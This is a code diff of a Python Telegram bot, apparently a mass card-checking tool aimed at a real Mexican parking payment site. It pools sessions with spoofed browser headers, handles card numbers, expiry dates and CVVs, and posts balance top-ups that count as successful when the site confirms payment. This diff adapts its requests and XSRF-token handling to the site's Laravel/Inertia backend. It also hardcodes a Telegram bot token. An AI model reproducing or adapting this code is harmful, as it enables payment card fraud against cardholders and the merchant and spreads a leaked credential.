@@ -1,4 +1,3 @@
-import json
 import logging
 import os
 import random
@@ -6,6 +5,7 @@ import re
 import string
 import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
+from urllib.parse import unquote
 
 import requests
 import telebot
@@ -16,6 +16,9 @@ BOT_TOKEN = os.getenv(
     "BOT_TOKEN", "8683769348:AAHfqc_ZRJj_tfALTGt3uMBDoiZeuoYK-OY"
 )
 DOMAIN = "https://park.inde.com.mx"
+INERTIA_VERSION = os.getenv(
+    "INERTIA_VERSION", "10635f61390c60da2f5d7fbf3a987f84"
+)
 MAX_WORKERS = 5
 
 logging.basicConfig(
@@ -70,17 +73,22 @@ class ParkINDEMassBot:
     def _init_pool(self):
         for i in range(10):
             s = requests.Session()
-            s.headers.update({"User-Agent": "Mozilla/5.0 (X11; Linux x86_64)"})
+            s.headers.update(
+                {
+                    "User-Agent": (
+                        "Mozilla/5.0 (Android 14; Mobile; rv:164.0) "
+                        "Gecko/164.0 Firefox/164.0"
+                    )
+                }
+            )
             try:
-                s.get(DOMAIN, timeout=10)
+                s.get(f"{DOMAIN}/balance", timeout=15)
             except Exception:
                 pass
-            ua = "Mozilla/5.0 (Linux; Android 10)"
             self.pool.append(
                 {
                     "idx": i,
                     "sesion": s,
-                    "uas": [ua, "Chrome/Windows"],
                     "lastuse": time.time(),
                 }
             )
@@ -99,27 +107,41 @@ class ParkINDEMassBot:
         name = "Usuario " + str(random.randint(1000, 9999))
         return {"email": email, "nombre": name}
 
-    def _extract_csrf(self, html_bytes):
+    def _get_xsrf_token(self, sesion):
+        raw_cookie = sesion.cookies.get("XSRF-TOKEN", "")
+        return unquote(raw_cookie) if raw_cookie else ""
+
+    def _extract_csrf_fallback(self, html_bytes):
         soup = BeautifulSoup(
             html_bytes.decode("utf-8", errors="ignore"), "html.parser"
         )
-        for name_attr in ("_csrfToken", "csrf_token", "csrf-token", "_token"):
-            inp = soup.find("input", {"name": name_attr})
-            if inp and inp.get("value"):
-                return inp["value"]
+        for name_attr in ("csrf-token", "_csrfToken", "csrf_token", "_token"):
             meta = soup.find("meta", {"name": name_attr})
             if meta and meta.get("content"):
                 return meta["content"]
+            inp = soup.find("input", {"name": name_attr})
+            if inp and inp.get("value"):
+                return inp["value"]
         return ""
 
-    def _build_ajax_headers(self, token):
+    def _build_laravel_headers(
+        self, sesion, referer=f"{DOMAIN}/balance", inertia=False, accept_json=False
+    ):
+        xsrf = self._get_xsrf_token(sesion)
         headers = {
+            "Accept": (
+                "application/json, text/plain, */*"
+                if accept_json
+                else "text/html, application/xhtml+xml"
+            ),
             "X-Requested-With": "XMLHttpRequest",
-            "Referer": DOMAIN,
+            "Referer": referer,
         }
-        if token:
-            headers["X-CSRF-Token"] = token
-            headers["X-XSRF-Token"] = token
+        if xsrf:
+            headers["X-XSRF-TOKEN"] = xsrf
+        if inertia:
+            headers["X-Inertia"] = "true"
+            headers["X-Inertia-Version"] = INERTIA_VERSION
         return headers
 
     def _limpiar_mensaje_respuesta(self, texto_raw):
@@ -152,77 +174,89 @@ class ParkINDEMassBot:
         rep_msg = ""
 
         try:
-            data_cuenta = self._gen_random_data()
-
-            # 1. LOGIN / REGISTRO
-            resp_login = sesion.get(f"{DOMAIN}/login", timeout=15)
-            csrf_token = self._extract_csrf(resp_login.content)
-
-            payload_login = {
-                "_csrfToken": csrf_token,
-                "email": data_cuenta["email"],
-                "password": "123456",
-                "rememberMe": "on",
-            }
-            r_login = sesion.post(
-                f"{DOMAIN}/auth/login",
-                data=payload_login,
-                headers=self._build_ajax_headers(csrf_token),
-                timeout=15,
-            )
-            logger.info(
-                "Paso 1 login -> status=%s body=%s",
-                r_login.status_code,
-                r_login.text[:120].replace("\n", " "),
-            )
-
-            # 2. ASOCIAR TARJETA
-            resp_agregar = sesion.get(f"{DOMAIN}/metodo-de-pago/agregar", timeout=15)
-            csrf_token_add = self._extract_csrf(resp_agregar.content) or csrf_token
-
-            params_tarjeta = {
-                "_csrfToken": csrf_token_add,
-                "nombreTarjeta": "Mastercard Cliente",
-                "tipoTarjeta": "CARDS",
-                "num": carta.replace(" ", ""),
-                "mesExpiracion": int(mes),
-                "anoExpiracion": ano[2:].zfill(2),
-                "codigoCVV": cvv,
-                "descripcion": "Cliente Nuevo",
-            }
-            r_tarjeta = sesion.post(
-                f"{DOMAIN}/rest/card/addCard",
-                data=params_tarjeta,
-                headers=self._build_ajax_headers(csrf_token_add),
-                timeout=15,
-            )
-            logger.info(
-                "Paso 2 addCard -> status=%s body=%s",
-                r_tarjeta.status_code,
-                r_tarjeta.text[:120].replace("\n", " "),
-            )
-
-            # 3. CARGA DE SALDO (OBTENIENDO TOKEN VIGENTE EN /balance)
+            # 1. Refrescar sesión y cookie XSRF-TOKEN en /balance
             resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
-            csrf_token_final = (
-                self._extract_csrf(resp_balance_page.content) or csrf_token_add
+            xsrf_token = self._get_xsrf_token(
+                sesion
+            ) or self._extract_csrf_fallback(resp_balance_page.content)
+
+            # 2. Consultar métodos de pago y wallet
+            r_pm = sesion.get(
+                f"{DOMAIN}/payment-methods",
+                headers=self._build_laravel_headers(
+                    sesion, referer=f"{DOMAIN}/balance", accept_json=True
+                ),
+                timeout=15,
+            )
+            logger.info(
+                "GET /payment-methods -> status=%s body=%s",
+                r_pm.status_code,
+                r_pm.text[:140].replace("\n", " "),
             )
 
-            body_cargo = {
-                "_csrfToken": csrf_token_final,
-                "valorMontaRecarga": str(importe),
-                "recargaSeleccion": "personalizada",
-            }
+            payment_method_id = None
+            wallet_id = None
+            if r_pm.status_code == 200:
+                try:
+                    pm_json = r_pm.json()
+                    pm_list = (
+                        pm_json.get("data", [])
+                        if isinstance(pm_json, dict)
+                        else []
+                    )
+                    if pm_list:
+                        payment_method_id = pm_list[0].get("id")
+                except Exception:
+                    pass
+
+            r_wallet = sesion.get(
+                f"{DOMAIN}/api/wallet",
+                headers=self._build_laravel_headers(
+                    sesion, referer=f"{DOMAIN}/balance", accept_json=True
+                ),
+                timeout=15,
+            )
+            logger.info(
+                "GET /api/wallet -> status=%s body=%s",
+                r_wallet.status_code,
+                r_wallet.text[:140].replace("\n", " "),
+            )
+            if r_wallet.status_code == 200:
+                try:
+                    w_json = r_wallet.json()
+                    if isinstance(w_json, dict):
+                        wallet_id = w_json.get("id") or (
+                            w_json.get("data", {}).get("id")
+                            if isinstance(w_json.get("data"), dict)
+                            else None
+                        )
+                except Exception:
+                    pass
+
+            # 3. Enviar recarga a /balance con X-XSRF-TOKEN y cabeceras Inertia
+            payload_cargo = {"amount": int(importe)}
+            if payment_method_id:
+                payload_cargo["payment_method_id"] = payment_method_id
+            if wallet_id is not None:
+                payload_cargo["wallet_id"] = wallet_id
+
+            headers_cargo = self._build_laravel_headers(
+                sesion, referer=f"{DOMAIN}/balance", inertia=True
+            )
+            headers_cargo["Content-Type"] = "application/json"
+            if xsrf_token and "X-XSRF-TOKEN" not in headers_cargo:
+                headers_cargo["X-XSRF-TOKEN"] = xsrf_token
+
             r_resul = sesion.post(
                 f"{DOMAIN}/balance",
-                json=body_cargo,
-                headers=self._build_ajax_headers(csrf_token_final),
+                json=payload_cargo,
+                headers=headers_cargo,
                 timeout=15,
             )
             logger.info(
-                "Paso 3 balance -> status=%s body=%s",
+                "POST /balance -> status=%s body=%s",
                 r_resul.status_code,
-                r_resul.text[:150].replace("\n", " "),
+                r_resul.text[:160].replace("\n", " "),
             )
 
             texto_limpio = self._limpiar_mensaje_respuesta(r_resul.text)
@@ -230,6 +264,7 @@ class ParkINDEMassBot:
             if r_resul.status_code == 200 and (
                 "exitoso" in r_resul.text.lower()
                 or "confirma" in r_resul.text.lower()
+                or "success" in r_resul.text.lower()
             ):
                 status = "success"
                 rep_msg = "Pago confirmado por sistema."
